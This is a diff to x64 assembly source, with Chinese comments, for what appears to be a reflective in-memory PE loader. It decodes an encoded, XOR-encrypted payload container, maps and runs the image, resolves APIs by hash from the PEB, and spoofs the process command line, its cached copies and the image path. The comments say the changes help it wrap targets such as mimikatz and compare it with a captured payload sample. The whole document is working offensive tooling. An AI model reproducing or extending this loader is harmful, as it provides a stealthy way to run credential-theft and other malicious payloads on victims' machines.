@@ -383,16 +383,25 @@ b64_start:
 ;   +0x10 u32 ImportRVA
 ;   +0x14 u32 RelocRVA
 ;   +0x18 u32 RelocSize
-;   +0x1C u32 TLSRVA          0 = 没有 TLS 目录
+;   +0x1C u32 TLSRVA           0 = 没有 TLS 目录
 ;   +0x20 u32 TLSSize
-;   +0x24 u32 NSect
-;   +0x28 u32 KeyLen          0 = 节数据不加密
-;   +0x2C ...   Key[KeyLen]
-;   +0x2C+KeyLen: NSect × { u32 RVA, u32 DataOff, u32 RawSize }   DataOff 相对容器起点
-;   之后：各节数据紧排
+;   +0x24 u32 PdataRVA
+;   +0x28 u32 PdataSize
+;   +0x2C u32 HdrSize
+;   +0x30 u32 HdrOff
+;   +0x34 u32 NSect
+;   +0x38 u32 KeyLen           0 = 节数据不加密
+;   +0x3C ...   Key[KeyLen]
+;   之后  NSect × { u32 RVA, u32 DataOff, u32 RawSize }      DataOff 相对容器起点
+;   之后  u32 CmdLen + UTF-16LE 命令行
+;   之后  u32 ModLen + UTF-16LE 模块全路径（含结尾 NUL）
+;   之后  u32 MuiTotal + 2× { u32 Len + UTF-16LE MUI 候选路径 }
+;   之后  PE 头 blob（HdrSize 字节，原样）
+;   之后  各节数据紧排（RawSize 字节，密钥循环异或）
 ;
 ; 与样本 payload_x64(1).bin 的容器同思路（头 + 节表 + 密钥 + 紧排节数据），
-; 差别：节数可变（样本硬编码 5 节）、单把密钥（样本 3 把）、头 0x20 起（样本 0x6C）。
+; 差别：节数可变（样本硬编码 5 节）、单把密钥（样本 3 把）、头 0x3C 起（样本 0x6C），
+; 且多出 命令行 / 模块路径 / MUI 候选 三块附加数据。
 ; ===========================================================================
 
 ; ---------------------------------------------------------------------------
@@ -626,6 +635,8 @@ b64_imports:
     lea  rcx, [rsi + rax]
     call rbp                            ; LoadLibraryA(dll)
     mov  r14, rax                       ; hmod
+    test r14, r14
+    jz   .nextdsc_null                  ; 缺 DLL：跳过整个描述符而不是等 GetProcAddress 崩
 
     mov  r12d, [rbx + 0x00]             ; OriginalFirstThunk
     test r12d, r12d
@@ -655,6 +666,10 @@ b64_imports:
     add  r12, 8
     add  r13, 8
     jmp  .thunk
+.nextdsc_null:
+    ; 该 DLL 加载失败：IAT 保持原样（无法解析），但绝不继续用 NULL 句柄调 GetProcAddress
+    add  rbx, 0x14
+    jmp  .dsc
 .nextdsc:
     add  rbx, 0x14
     jmp  .dsc
@@ -687,12 +702,13 @@ b64_tls:
     push r13
     push r14
     push r15
-    sub  rsp, 0x40
+    sub  rsp, 0x48                      ; 8 次 push 后 rsp%16==8，再减 0x48 才对齐
 
     mov  r12, rcx                       ; 镜像
     mov  r13, rdx                       ; 容器
     mov  r14, r8                        ; kernel32
     mov  r15, r9                        ; VirtualAlloc
+    mov  qword [rsp + 0x30], 0          ; TLS 数据块（未分配时保持 0，别写脏值）
 
     mov  eax, [r13 + B64_H_TLSRVA]
     test eax, eax
@@ -772,7 +788,7 @@ b64_tls:
     jmp  .loop
 
 .done:
-    add  rsp, 0x40
+    add  rsp, 0x48
     pop  r15
     pop  r14
     pop  r13
@@ -784,61 +800,375 @@ b64_tls:
     ret
 
 ; ---------------------------------------------------------------------------
-b64_fix_cmdline:                        ; rcx = 容器, r8 = kernel32 基址
-    push rsi
+; b64_fix_cmdline: 建立目标程序能看到的命令行，并同步 CRT / kernelbase 的缓存
+;   rcx = 容器, rdx = lpParameter（运行器传的运行期参数，可为 NULL）, r8 = kernel32
+;
+; 参数来源优先级：
+;   1) lpParameter；但它和宿主命令行的 argv[1]（payload 路径）相同时，
+;      那是 runshc 之类运行器把 payload 路径当参数传进来的假象，丢弃；
+;   2) 宿主命令行里 payload 路径之后的 argv[2..]；
+;   3) 容器里烘焙的默认命令行。
+;
+; 命令行一律写进自己 VirtualAlloc 的缓冲区再改 PEB 指针：
+;   宿主 CommandLine.Buffer 长度有限，就地覆盖会踩坏堆。
+;
+; 改完 PEB 还必须同步三处缓存，否则目标程序（Win11 的 kernelbase
+; GetCommandLineW 缓存、msvcrt 的 _wcmdln）读到的还是宿主命令行。
+; ---------------------------------------------------------------------------
+b64_fix_cmdline:
     push rbx
+    push rbp
+    push rsi
+    push rdi
     push r12
     push r13
     push r14
     push r15
-    sub  rsp, 0x28
+    sub  rsp, 0x88
+    ; 0x20 cmdp    0x28 cmdlen
+    ; 0x30 modp    0x38 modlen
+    ; 0x40 argptr  0x48 arglen
+    ; 0x50 新命令行缓冲区
+    ; 0x58 宿主命令行 ptr    0x60 宿主命令行长度（字节）
+    ; 0x68 宿主 argv[1] ptr  0x70 argv[1] 长度
+    ; 0x78 宿主 argv[2..] ptr 0x80 argv[2..] 长度
+    ; 0x28 复用为 GPA / LLA 的临时槽
 
     mov  r12, rcx
-    mov  [rsp + 0x20], r8               ; kernel32
+    mov  rbp, rdx
+    mov  r13, r8
     mov  rbx, gs:[0x60]
     mov  rbx, [rbx + 0x20]              ; ProcessParameters
     test rbx, rbx
     jz   .ret
 
+    ; ---- 先把宿主原始命令行分词（马上要改写 PEB）----
+    mov  qword [rsp + 0x68], 0
+    mov  qword [rsp + 0x70], 0
+    mov  qword [rsp + 0x78], 0
+    mov  qword [rsp + 0x80], 0
+    mov  rax, [rbx + 0x78]              ; 宿主 CommandLine.Buffer
+    mov  [rsp + 0x58], rax
+    movzx ecx, word [rbx + 0x70]        ; 宿主 CommandLine.Length（字节）
+    mov  [rsp + 0x60], rcx
+    test rax, rax
+    jz   .host_done
+    test rcx, rcx
+    jz   .host_done
+
+    mov  rsi, rax
+    lea  rdx, [rax + rcx]               ; 末尾（不含 NUL）
+    call b64_skip_ws
+    call b64_skip_tok                   ; 跳过 argv[0]（运行器自己的路径）
+    call b64_skip_ws
+    mov  [rsp + 0x68], rsi              ; argv[1] 起点
+    mov  rdi, rsi
+    call b64_skip_tok
+    mov  rax, rsi
+    sub  rax, rdi
+    mov  [rsp + 0x70], rax              ; argv[1] 长度
+    call b64_skip_ws
+    mov  [rsp + 0x78], rsi              ; argv[2..] 起点
+    mov  rax, rdx
+    sub  rax, rsi
+    jbe  .host_done
+.host_trim:
+    test rax, rax
+    jz   .host_done
+    movzx ecx, word [rsi + rax - 2]
+    cmp  ecx, 0x20
+    je   .host_trim_next
+    cmp  ecx, 0x09
+    jne  .host_trim_done
+.host_trim_next:
+    sub  rax, 2
+    jmp  .host_trim
+.host_trim_done:
+    mov  [rsp + 0x80], rax              ; argv[2..] 长度
+.host_done:
+
+    ; ---- 定位容器里的 cmd / modpath 块 ----
     mov  eax, [r12 + B64_H_NSECT]       ; NSect
     lea  eax, [rax + rax*2]
     shl  eax, 2
-    mov  edx, [r12 + B64_H_KEYLEN]      ; KeyLen
-    lea  r13, [r12 + B64_H_KEY]
-    add  r13, rdx
-    add  r13, rax
+    mov  ecx, [r12 + B64_H_KEYLEN]      ; KeyLen
+    lea  rsi, [r12 + B64_H_KEY]
+    add  rsi, rcx
+    add  rsi, rax                       ; -> cmd blob（u32 字节数 + 数据）
+    mov  eax, [rsi]
+    lea  rdi, [rsi + rax + 4]           ; -> modpath blob
+    test eax, eax
+    jz   .no_cmd
+    lea  rcx, [rsi + 4]
+    mov  [rsp + 0x20], rcx              ; cmdp
+    mov  [rsp + 0x28], rax              ; cmdlen
+    jmp  .mod
+.no_cmd:
+    mov  qword [rsp + 0x20], 0
+    mov  qword [rsp + 0x28], 0
+.mod:
+    mov  eax, [rdi]
+    test eax, eax
+    jz   .no_mod
+    lea  rcx, [rdi + 4]
+    mov  [rsp + 0x30], rcx              ; modp（含结尾 NUL）
+    mov  [rsp + 0x38], rax              ; modlen
+    jmp  .args
+.no_mod:
+    mov  qword [rsp + 0x30], 0
+    mov  qword [rsp + 0x38], 0
 
-    mov  ecx, [r13]                     ; 命令行字节数
-    test ecx, ecx
-    jnz  .have_cmd
-    lea  rsi, [rel b64_fake_name]       ; 缺省 "X.exe"
-    mov  ecx, 10
-    jmp  .set
-.have_cmd:
-    add  r13, 4
-    mov  rsi, r13
-.set:
-    mov  r14, rsi                       ; UTF-16 源
-    mov  r15d, ecx                      ; 字节数
+    ; ---- 决定额外参数：lpParameter 优先 ----
+.args:
+    mov  qword [rsp + 0x40], 0
+    mov  qword [rsp + 0x48], 0
+    mov  rsi, rbp
+    test rsi, rsi
+    jz   .build                         ; NULL → 用打包时烘焙的命令行
+    cmp  word [rsi], 0
+    je   .build
+    xor  edx, edx
+.scan:
+    movzx eax, word [rsi + rdx*2]
+    test eax, eax
+    jz   .scan_done
+    cmp  eax, 0x20
+    jae  .scan_next
+    cmp  eax, 0x09                      ; 允许 Tab
+    jne  .build                         ; 控制字符 → 当作非法指针，忽略
+.scan_next:
+    inc  edx
+    cmp  edx, 2048
+    jb   .scan
+    jmp  .build
+.scan_done:
+    test edx, edx
+    jz   .build
+    lea  rax, [rdx + rdx]               ; lpParameter 字节长度
 
-    mov  rdi, [rbx + 0x78]              ; 原 CommandLine.Buffer
-    test rdi, rdi
-    jz   .keep
-    mov  rdx, rcx
-    cld
-    rep  movsb                          ; 直接覆盖原缓冲
-    mov  word [rdi], 0                  ; 末尾补 NUL（解析器靠它停）
-    mov  rcx, rdx
-.keep:
-    mov  word [rbx + 0x70], cx          ; Length
-    mov  word [rbx + 0x72], cx          ; MaximumLength
+    ; ---- 和宿主 argv[1] 比对：相同 = 运行器把 payload 路径当参数传了 ----
+    mov  rcx, [rsp + 0x70]
+    test rcx, rcx
+    jz   .take_param
+    cmp  rax, rcx
+    jne  .take_param
+    mov  r8, [rsp + 0x68]               ; 宿主 argv[1]
+    mov  r9, rsi                        ; lpParameter
+.cmp_loop:
+    test rcx, rcx
+    jz   .use_host_argv                 ; 完全一致 → 丢弃 lpParameter
+    movzx eax, word [r9]
+    movzx edx, word [r8]
+    or   eax, 0x20                      ; 大小写无关
+    or   edx, 0x20
+    cmp  eax, edx
+    jne  .take_param
+    add  r8, 2
+    add  r9, 2
+    sub  rcx, 2
+    jmp  .cmp_loop
 
-    ; ---- 同步 kernelbase 的 GetCommandLineA 缓存 ----
-    ; 宿主进程启动时已经 pop 过 ANSI 缓存，光改 PEB 对它无效；mingw CRT 的
-    ; argv 正是从这里取的。做法：拿到缓存指针，把我们的串就地转成 ANSI 覆盖。
-    mov  rdx, [rsp + 0x20]
-    test rdx, rdx
+.take_param:
+    mov  [rsp + 0x40], rsi              ; argptr
+    call b64_arglen                     ; -> rax = rsi 指向的宽串字节长度
+    mov  [rsp + 0x48], rax
+    jmp  .build
+
+.use_host_argv:
+    ; 运行器把 payload 路径当参数传了进来 → 丢弃它，回退到打包时烘焙的命令行。
+    ; （宿主 argv[2..] 的提取对容器模式没有意义：运行器自己的参数就是 payload 路径。）
+    mov  qword [rsp + 0x48], 0
+    jmp  .build
+
+    ; ---- 决定缓冲区大小 ----
+.build:
+    mov  rax, [rsp + 0x48]
+    test rax, rax
+    jz   .use_cmd
+    mov  rcx, [rsp + 0x38]
+    test rcx, rcx
+    jz   .size_args_only
+    lea  r11, [rcx + rax + 8]           ; "path" SP args NUL
+    jmp  .alloc
+.size_args_only:
+    lea  r11, [rax + 4]
+    jmp  .alloc
+.use_cmd:
+    mov  rcx, [rsp + 0x28]
+    test rcx, rcx
+    jz   .use_path
+    lea  r11, [rcx + 4]
+    jmp  .alloc
+.use_path:
+    mov  rcx, [rsp + 0x38]
+    test rcx, rcx
+    jz   .ret                           ; 什么可用的都没有
+    lea  r11, [rcx + 4]
+
+.alloc:
+    cmp  r11, 0xFFFC
+    ja   .ret                           ; 超出 Length/MaximumLength(u16) 表达范围
+    mov  rdx, r13
+    mov  r8d, HASH_VIRTUALALLOC
+    call b64_find_export
+    test rax, rax
     jz   .ret
+    xor  ecx, ecx
+    mov  rdx, r11
+    mov  r8d, 0x3000                    ; MEM_COMMIT|MEM_RESERVE
+    mov  r9d, 0x04                      ; PAGE_READWRITE
+    call rax
+    test rax, rax
+    jz   .ret
+    mov  [rsp + 0x50], rax
+    mov  rdi, rax
+    cld
+
+    ; ---- 拼命令行 ----
+    mov  rax, [rsp + 0x48]
+    test rax, rax
+    jz   .w_cmd
+    mov  rcx, [rsp + 0x38]
+    test rcx, rcx
+    jz   .w_args
+    mov  word [rdi], 0x22               ; 程序名带引号，含空格的路径才不会被拆词
+    add  rdi, 2
+    mov  rsi, [rsp + 0x30]
+    mov  rcx, [rsp + 0x38]
+    sub  rcx, 2                         ; 去掉结尾 NUL
+    rep  movsb
+    mov  word [rdi], 0x22
+    add  rdi, 2
+    mov  word [rdi], 0x20
+    add  rdi, 2
+.w_args:
+    mov  rsi, [rsp + 0x40]
+    mov  rcx, [rsp + 0x48]
+    rep  movsb
+    jmp  .finish
+.w_cmd:
+    mov  rcx, [rsp + 0x28]
+    test rcx, rcx
+    jz   .w_path
+    mov  rsi, [rsp + 0x20]
+    rep  movsb
+    jmp  .finish
+.w_path:
+    mov  word [rdi], 0x22
+    add  rdi, 2
+    mov  rsi, [rsp + 0x30]
+    mov  rcx, [rsp + 0x38]
+    sub  rcx, 2
+    rep  movsb
+    mov  word [rdi], 0x22
+    add  rdi, 2
+.finish:
+    mov  word [rdi], 0
+
+    ; ---- 改 PEB 指向新缓冲区 ----
+    mov  rax, [rsp + 0x50]
+    mov  [rbx + 0x78], rax              ; CommandLine.Buffer
+    mov  rdx, rdi
+    sub  rdx, rax                       ; 已写字节数（不含 NUL）
+    mov  [rbx + 0x70], dx               ; Length
+    movzx eax, dx
+    add  eax, 2
+    mov  [rbx + 0x72], ax               ; MaximumLength
+
+    ; ---- GetProcAddress / LoadLibraryA（b64_hooks 还没跑，自己解析）----
+    mov  rdx, r13
+    mov  r8d, HASH_GETPROCADDRESS
+    call b64_find_export
+    test rax, rax
+    jz   .ret
+    mov  r14, rax                       ; GPA
+    mov  rdx, r13
+    mov  r8d, HASH_LOADLIBRARYA
+    call b64_find_export
+    mov  r15, rax                       ; LLA（可能为 0）
+
+    ; ---- 1) kernelbase!GetCommandLineW 的缓存指针（Win11 走这条）----
+    mov  rdx, r13
+    mov  r8d, HASH_GETMODULEHANDLEA
+    call b64_find_export
+    test rax, rax
+    jz   .sync_msvcrt
+    lea  rcx, [rel b64_str_kbase]
+    call rax                            ; GetModuleHandleA("kernelbase.dll")
+    test rax, rax
+    jz   .sync_msvcrt
+    mov  rcx, rax
+    lea  rdx, [rel b64_str_gclw]
+    call r14                            ; GetProcAddress
+    test rax, rax
+    jz   .sync_msvcrt
+    cmp  byte [rax], 0x48               ; mov rax, [rip+disp32]
+    jne  .sync_msvcrt
+    cmp  byte [rax+1], 0x8B
+    jne  .sync_msvcrt
+    cmp  byte [rax+2], 0x05
+    jne  .sync_msvcrt
+    mov  edx, [rax+3]                   ; disp32（有符号）
+    movsxd rdx, edx
+    lea  rdx, [rax + rdx + 7]           ; 缓存变量地址 = 下一条指令 + disp32
+    ; 不直接改缓存指针：目标程序（尤其 C++ 类）可能已经把
+    ; 原指针存进自己的结构里，换掉反而造成前后不一致。
+    ; 这里改成就地拆写原字符串，指针不变。
+    mov  rdi, [rdx]                     ; 原字符串（写入目标）
+    test rdi, rdi
+    jz   .sync_ansi
+    mov  r10, [rsp + 0x50]              ; 新命令行（源）
+    mov  rsi, rdi                       ; 计数用旧指针
+    xor  rcx, rcx
+.gclw_cnt_old:
+    cmp  word [rsi + rcx*2], 0
+    je   .gclw_old_ok
+    inc  rcx
+    cmp  rcx, 0x8000
+    jb   .gclw_cnt_old
+    jmp  .sync_ansi
+.gclw_old_ok:
+    xor  rdx, rdx
+.gclw_cnt_new:
+    cmp  word [r10 + rdx*2], 0
+    je   .gclw_new_ok
+    inc  rdx
+    cmp  rdx, 0x8000
+    jb   .gclw_cnt_new
+    jmp  .sync_msvcrt
+.gclw_new_ok:
+    cmp  rdx, rcx                       ; 原缓存放得下才写
+    ja   .sync_ansi
+    inc  rdx                            ; + NUL
+    mov  rcx, rdx
+    mov  rsi, r10                       ; 源 = 新命令行
+    rep  movsw                          ; 写入原缓存字符串
+    jmp  .sync_msvcrt
+.sync_msvcrt:
+
+    ; ---- 2) msvcrt 的 _wcmdln（仅 MSVC 目标：打包时判断并定义 B64_MSVCRT）----
+%ifdef B64_MSVCRT
+    test r15, r15
+    jz   .sync_ansi
+    lea  rcx, [rel b64_str_msvcrt]
+    call r15                            ; LoadLibraryA("msvcrt.dll")
+    test rax, rax
+    jz   .sync_ansi
+    mov  rcx, rax
+    lea  rdx, [rel b64_str_wcmdln]
+    call r14
+    test rax, rax
+    jz   .sync_ansi
+    mov  rcx, [rsp + 0x50]
+    mov  [rax], rcx                     ; _wcmdln = 新命令行
+%endif
+.sync_ansi:
+
+
+    ; ---- 3) kernelbase 的 ANSI 命令行缓存（就地转 ANSI 覆盖）----
+    ; 宿主启动时已经 pop 过 ANSI 缓存，只改 PEB 对 mingw CRT 的 argv 无效；
+    ; 缓存放不下就整体放弃，绝不越界写。
+    mov  rdx, r13
     mov  r8d, HASH_GETCMDLINEA
     call b64_find_export
     test rax, rax
@@ -848,7 +1178,6 @@ b64_fix_cmdline:                        ; rcx = 容器, r8 = kernel32 基址
     jz   .ret
     mov  rdi, rax
 
-    ; 现有缓存长度（不含 NUL）
     xor  rcx, rcx
 .len_old:
     cmp  byte [rdi + rcx], 0
@@ -858,22 +1187,29 @@ b64_fix_cmdline:                        ; rcx = 容器, r8 = kernel32 基址
     jb   .len_old
     jmp  .ret
 .len_ok:
-    mov  r9, r15
-    shr  r9, 1                          ; 需要的字符数
-    cmp  r9, rcx
+    mov  r8, [rsp + 0x50]
+    xor  edx, edx
+.cnt:
+    cmp  word [r8 + rdx*2], 0
+    je   .cnt_done
+    inc  rdx
+    cmp  rdx, 0x8000
+    jb   .cnt
+    jmp  .ret
+.cnt_done:
+    cmp  rdx, rcx
     ja   .ret                           ; 放不下就放弃（避免踩坏堆）
-
-    mov  rsi, r14
-    mov  rcx, r9
+    mov  rcx, rdx
+    mov  rsi, r8
 .cnv:
     test rcx, rcx
     jz   .cnv_done
-    movzx eax, word [rsi]
-    test eax, eax
+    movzx r9d, word [rsi]
+    test r9d, r9d
     jz   .cnv_done
-    cmp  eax, 0x7F
+    cmp  r9d, 0x7F
     ja   .ret                           ; 非 ASCII 就整体放弃，别写半截
-    mov  [rdi], al
+    mov  [rdi], r9b
     inc  rdi
     add  rsi, 2
     dec  rcx
@@ -881,13 +1217,80 @@ b64_fix_cmdline:                        ; rcx = 容器, r8 = kernel32 基址
 .cnv_done:
     mov  byte [rdi], 0
 .ret:
-    add  rsp, 0x28
+    add  rsp, 0x88
     pop  r15
     pop  r14
     pop  r13
     pop  r12
-    pop  rbx
+    pop  rdi
     pop  rsi
+    pop  rbp
+    pop  rbx
+    ret
+
+; ---------------------------------------------------------------------------
+; b64_arglen: rcx 无关，入参 rsi = 宽串 -> rax = 字节数（不含 NUL，上限 2048 字符）
+; ---------------------------------------------------------------------------
+b64_arglen:
+    push rcx
+    xor  ecx, ecx
+.loop:
+    cmp  word [rsi + rcx*2], 0
+    je   .done
+    inc  rcx
+    cmp  rcx, 2048
+    jb   .loop
+.done:
+    lea  rax, [rcx + rcx]
+    pop  rcx
+    ret
+
+; ---------------------------------------------------------------------------
+; 宿主命令行分词小工具（rdx = 末尾指针，rsi 为游标）
+;   b64_skip_ws  : 跳过空白
+;   b64_skip_tok : 跳过当前 token（引号感知）
+; ---------------------------------------------------------------------------
+
+b64_skip_ws:
+    cmp  rsi, rdx
+    jae  .out
+    movzx eax, word [rsi]
+    cmp  eax, 0x20
+    je   .next
+    cmp  eax, 0x09
+    jne  .out
+.next:
+    add  rsi, 2
+    jmp  b64_skip_ws
+.out:
+    ret
+
+b64_skip_tok:
+    cmp  rsi, rdx
+    jae  .out
+    movzx eax, word [rsi]
+    cmp  eax, 0x22                      ; '"'
+    jne  .bare
+    add  rsi, 2
+.quoted:
+    cmp  rsi, rdx
+    jae  .out
+    movzx eax, word [rsi]
+    add  rsi, 2
+    cmp  eax, 0x22
+    jne  .quoted
+    ret
+.bare:
+    cmp  rsi, rdx
+    jae  .out
+    movzx eax, word [rsi]
+    cmp  eax, 0x20
+    je   .out
+    cmp  eax, 0x09
+    je   .out
+    add  rsi, 2
+    jmp  b64_skip_tok
+.out:
     ret
 
 b64_fake_name:
@@ -989,13 +1392,16 @@ b64_shim_fmt:
     push rdi
     push r12
     push r13
-    sub  rsp, 0x30                  ; 帧 + 3 个栈参的副本位（保持 16 对齐）
-    ; 把调用方的第 5/6/7 个栈参复制到本帧（原栈参在 rsp+0x80/0x88/0x90）
-    mov  rax, [rsp+0x80]
-    mov  [rsp+0x20], rax
-    mov  rax, [rsp+0x88]
-    mov  [rsp+0x28], rax
+    sub  rsp, 0x40                  ; 帧 + 3 个栈参的副本位（保持 16 对齐）
+    ; 把调用方的第 5/6/7 个栈参复制到本帧，供转发的真函数直接读。
+    ; 本帧 = 5×8(保存) + 0x40 = 0x68，加上入口 8B 返回地址共 0x70；
+    ; 调用方 arg5/6/7 在入口 [rsp+0x28/0x30/0x38]，即当前 [rsp+0x90/0x98/0xA0]。
+    ; 转发位置固定为 [rsp+0x20/0x28/0x30]，保存寄存器从 [rsp+0x40] 起，互不重叠。
     mov  rax, [rsp+0x90]
+    mov  [rsp+0x20], rax
+    mov  rax, [rsp+0x98]
+    mov  [rsp+0x28], rax
+    mov  rax, [rsp+0xA0]
     mov  [rsp+0x30], rax
     mov  ebx, ecx                   ; flags
     mov  rsi, rdx                   ; src
@@ -1019,7 +1425,7 @@ b64_shim_fmt:
     mov  r9d, r13d
     call qword [rel b64_g_fmt]
 .out:
-    add  rsp, 0x30
+    add  rsp, 0x40
     pop  r13
     pop  r12
     pop  rdi
@@ -1067,6 +1473,7 @@ b64_dfile_get:
     ret
 
 ; GetModuleFileNameW shim: rcx=hModule rdx=buf r8d=size
+; 返回拷贝的字符数（不含结尾 NUL，与真函数一致）
 b64_shim_gmfn:
     test rcx, rcx
     jnz  .real
@@ -1075,9 +1482,10 @@ b64_shim_gmfn:
     jz   .real
     mov  eax, [rel b64_g_mp_len]
     shr  eax, 1
-    jz   .real
+    dec  eax                        ; mp_len 含结尾 NUL，字符数要减一
+    jle  .real
     mov  r10d, r8d
-    dec  r10d
+    dec  r10d                       ; 缓冲区要留 NUL
     jle  .real
     cmp  eax, r10d
     jbe  .len_ok
@@ -1089,11 +1497,13 @@ b64_shim_gmfn:
     mov  ecx, eax
     mov  rsi, r9
     mov  rdi, rdx
+    mov  r11d, eax
     rep  movsw
     mov  word [rdi], 0
     pop  rdi
     pop  rsi
     pop  rcx
+    mov  eax, r11d
     ret
 .real:
     mov  rax, [rel b64_g_gmfn]
@@ -1108,7 +1518,7 @@ b64_shim_lsw:
     push rdi
     push r12
     sub  rsp, 0x30
-    mov  ebx, ecx                   ; hInstance
+    mov  rbx, rcx                   ; hInstance（保持 64 位，模块句柄可能 >4GB）
     mov  esi, edx                   ; id
     mov  rbp, r8                    ; buf
     mov  r12d, r9d                  ; cch
@@ -1153,15 +1563,15 @@ b64_shim_lsw:
     test eax, eax
     jz   .out
 .clr:
+    ; 成功取到字符串：清掉 LoadStringW 失败时留下的 1812（ERROR_RESOURCE_TYPE_NOT_FOUND）
+    mov  r10d, eax                  ; 保存返回值（rax 是易失寄存器）
     mov  rcx, [rel b64_g_sle]
     test rcx, rcx
-    jz   .out
-    push rax
-    push rax
+    jz   .restore
     xor  ecx, ecx
     call qword [rel b64_g_sle]
-    pop  rax
-    pop  rax
+.restore:
+    mov  eax, r10d
 .out:
     add  rsp, 0x30
     pop  r12
@@ -1209,13 +1619,18 @@ b64_hooks:
     mov  [rel b64_g_mp_len], eax
 
     ; 同步 ProcessParameters.ImagePathName -> ModPath（部分组件按它定位自身）
+    ; Length 不含结尾 NUL，MaximumLength 含；两者都是 u16，不能按 u32 写
     mov  rax, gs:[0x60]
     mov  rax, [rax + 0x20]
     test rax, rax
     jz   .no_ipn
     mov  ecx, [rel b64_g_mp_len]
-    mov  [rax + 0x60], ecx
-    mov  [rax + 0x62], ecx
+    test ecx, ecx
+    jz   .no_ipn
+    mov  edx, ecx
+    sub  edx, 2                     ; 去掉结尾 NUL
+    mov  [rax + 0x60], dx           ; Length
+    mov  [rax + 0x62], cx           ; MaximumLength
     mov  rdx, [rel b64_g_mp_ptr]
     mov  [rax + 0x68], rdx
 .no_ipn:
@@ -1313,6 +1728,7 @@ b64_hooks:
     mov  [rel b64_g_szr], rax
 
     ; SetLastError：LoadStringW 回落到 MUI 成功后清掉 1812
+    mov  rcx, r13                   ; b64_find_export 会污染 rcx，必须重设模块基址
     lea  rdx, [rel b64_str_sle]
     call r14
     mov  [rel b64_g_sle], rax
@@ -1367,11 +1783,12 @@ b64_hooks:
     jmp  .next_thunk
 .try_fmt2:
     cmp  qword [rel b64_g_fmt2], 0
-    je   .next_thunk
+    je   .try_frw
     cmp  rax, [rel b64_g_fmt2]
-    jne  .next_thunk
+    jne  .try_frw
     lea  rcx, [rel b64_shim_fmt]
-    mov  [rsi], rcx
+    mov  [rsi], rcx                 ; 命中即写入，然后继续下一个 thunk
+    jmp  .next_thunk
 .try_frw:
     cmp  qword [rel b64_g_fr], 0
     je   .try_frex
@@ -1428,9 +1845,20 @@ b64_hooks:
 %1:
     cmp  rcx, [rel b64_g_img]
     jne  %%go
+    ; b64_dfile_get 内部会走 b64_find_export / LoadLibraryExW，会踩掉 rcx/rdx/r8/r9
+    ; （FindResourceW 的 lpType、FindResourceExW 的 lpName/wLanguage 都在里面），
+    ; 失败时连原句柄也要还回去，所以四个参数都要保存；4 次 push 后再补 8 字节保持 16 对齐。
+    push rcx
     push rdx
+    push r8
+    push r9
+    sub  rsp, 8
     call b64_dfile_get
+    add  rsp, 8
+    pop  r9
+    pop  r8
     pop  rdx
+    pop  rcx
     test rax, rax
     jz   %%go
     mov  rcx, rax
@@ -1445,7 +1873,7 @@ B64_RES_SHIM b64_shim_szr,  b64_g_szr
 %endif ; B64_NO_COMPAT
 
 ; b64_load_and_run: 容器 -> 镜像 -> 重定位 -> 导入 -> 跳入口
-;   输入: rcx = 容器指针
+;   输入: rcx = 容器指针, rdx = lpParameter（运行期参数，可为 NULL）
 ; ---------------------------------------------------------------------------
 
 b64_load_and_run:
@@ -1459,6 +1887,7 @@ b64_load_and_run:
     sub  rsp, 0x50
 
     mov  r12, rcx                       ; 容器
+    mov  [rsp + 0x28], rdx              ; lpParameter
 
     ; PEB -> kernel32
     mov  rax, gs:[0x60]
@@ -1554,7 +1983,10 @@ b64_load_and_run:
     call b64_tls
 
     ; 4) 让目标程序看到自己的名字而不是宿主命令行
+    ; （b64_fix_cmdline 需要知道镜像基址与容器才能判导入表）
+    mov  [rel b64_g_img], rbx
     mov  rcx, r12
+    mov  rdx, [rsp + 0x28]              ; lpParameter
     mov  r8, r15                        ; kernel32（解析 GetCommandLineA 用）
     call b64_fix_cmdline
 
@@ -1603,11 +2035,13 @@ b64_load_and_run:
 b64_run_start:
     and  rsp, -16                       ; 不依赖调用方栈对齐
     sub  rsp, 0x40
+    mov  [rsp + 0x20], rcx              ; 保存 lpParameter（CreateThread 的运行期参数）
     lea  rcx, [rel b64_data_block]
     call b64_decode_payload             ; rdi = 容器, rax = 长度
     test rax, rax
     jz   .dead
     mov  rcx, rdi
+    mov  rdx, [rsp + 0x20]              ; lpParameter -> b64_load_and_run
     call b64_load_and_run
 .dead:
     mov  rax, gs:[0x60]
@@ -1631,10 +2065,19 @@ b64_run_start:
 b64_raw_start:
     and  rsp, -16
     sub  rsp, 0x40
+    ; 保存线程入口参数：裹的外部 shellcode 是按
+    ; 「线程入口（rcx = lpParameter）」的约定被调用的，不能拿解码过程
+    ; 残留的脏值去调它（mimikatz 这类 C++ 目标会因此在交互模式
+    ; 抛 C++ 异常崩掉）。
+    mov  [rsp + 0x20], rcx
     lea  rcx, [rel b64_data_block]
     call b64_decode_payload             ; rdi = shellcode, rax = 长度
     test rax, rax
     jz   .dead
+    mov  rcx, [rsp + 0x20]              ; 还原 lpParameter
+    xor  edx, edx
+    xor  r8d, r8d
+    xor  r9d, r9d                       ; 其余参数寄存器也清掉
     call rdi                            ; 进 shellcode
     xor  r15d, r15d                     ; shellcode 自己返回了 -> exit 0
     jmp  .exit
@@ -1703,6 +2146,9 @@ z85_tab:
 b64_str_sle:        db 'SetLastError',0
 b64_str_fmt:        db 'FormatMessageW', 0
 b64_str_gmfw:       db 'GetModuleFileNameW', 0
+b64_str_gclw:       db 'GetCommandLineW', 0
+b64_str_wcmdln:     db '_wcmdln', 0
+
 
 
 b64_data_block:
